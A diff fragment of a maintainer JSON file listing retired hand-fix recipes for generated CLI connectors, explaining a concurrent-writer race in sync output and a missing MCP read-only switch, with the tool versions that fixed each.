+   "reason": "tools/maintainer/fleet_handfixes.json: Press 4.24.0 to 4.34.2 sync gives every --concurrency worker of its top-level pool the same writer (syncEventWriter, cmd.OutOrStdout() or in machine output cmd.ErrOrStderr()) and nothing serializes Write. os.Stdout tolerates that; the --deliver mirror (a bytes.Buffer) and the --receipt-file / --audit-dir capture (a running SHA-256) do not, so a sync with --concurrency above 1 can panic in bytes.Buffer.grow (seen on Windows CI, PR #655) or write a receipt whose hash does not match the output. Only the dependent-resource path wraps its writer (lockedWriter). Press 4.35.4 serializes the writer itself (mvanhorn/cli-printing-press#5371, the fix for #5369): sync wraps it once with ensureLockedWriter, the same lockedWriter its dependent path uses, so a connector printed at or above 4.35.4 needs no hand-fix, and the recipe keeps serving the ones printed below it."
+  },
+  {
+   "id": "mcp-read-only-switch",
+   "retired_at": "4.34.0",
+   "reason": "tools/maintainer/fleet_handfixes.json: Connectors printed on press 4.32.5 or earlier never read <PREFIX>_MCP_READ_ONLY: setting it to 1 left every write tool listed and the code-orchestration <api>_execute tool sending POST, PUT, PATCH and DELETE (#687 halopsa, #688 connectwise-manage, #689 syncro, #690 atera). Press 4.33.4 added the switch (cli-printing-press #4986) and the execute tool's non-GET refusal, and press 4.34.0 drops every tool without readOnlyHint=true at the end of RegisterTools (#5191), so a connector printed at or above 4.34.0 generates all of it. Below that, the recipe writes the press's own code: cliutil's MCPReadOnlyEnvVar and IsMCPReadOnlyEnv, the drop and dropNonReadOnlyTools at the end of RegisterTools, and, where code_orch.go exists, codeOrchBlockedByMCPReadOnly and the refusal in handleCodeOrchExecute."
   }
  ]
 }
